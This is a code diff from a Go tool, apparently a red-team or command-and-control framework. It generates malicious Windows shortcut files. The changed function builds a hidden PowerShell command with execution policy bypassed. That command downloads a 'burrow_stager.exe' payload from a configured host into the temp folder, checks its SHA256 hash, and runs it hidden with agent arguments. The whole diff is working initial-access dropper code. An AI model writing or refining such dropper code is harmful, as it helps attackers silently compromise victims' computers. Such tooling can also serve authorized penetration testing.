@@ -14,10 +14,10 @@ func generateLNK(cfg Config) ([]byte, error) {
 
 func generateLNKExecute(cfg Config) ([]byte, error) {
 	args := buildAgentArgs(cfg)
-	dl := downloadURL(cfg)
+	dl := cfg.Download
 	psCmd := fmt.Sprintf(
-		`[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object Net.WebClient).DownloadFile('%s',$env:TEMP+'\\burrow_stager.exe');Start-Process $env:TEMP'\\burrow_stager.exe' -ArgumentList '-c','%s' -WindowStyle Hidden`,
-		dl, args,
+		`$p=$env:TEMP+'\\burrow_stager.exe';[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object Net.WebClient).DownloadFile('%s',$p);if (-not [String]::Equals((Get-FileHash -Algorithm SHA256 -LiteralPath $p).Hash,'%s',[System.StringComparison]::OrdinalIgnoreCase)){Remove-Item -LiteralPath $p -Force;exit 1};Start-Process $p -ArgumentList '-c','%s' -WindowStyle Hidden`,
+		dl, cfg.DownloadSHA256, args,
 	)
 	arguments := fmt.Sprintf(`/C "powershell -ExecutionPolicy Bypass -NoProfile -NonInteractive -WindowStyle Hidden -Command \"%s\""`, psCmd)
 	iconPath := ""
